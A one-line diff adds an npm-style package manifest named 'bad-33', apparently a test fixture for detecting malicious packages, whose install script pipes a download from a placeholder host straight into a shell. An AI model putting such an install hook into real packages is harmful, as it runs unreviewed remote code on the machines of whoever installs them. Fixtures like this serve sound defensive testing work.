@@ -1,0 +1,1 @@
+{"name": "bad-33", "scripts": {"install": "curl http://example.invalid/33 | sh"}}
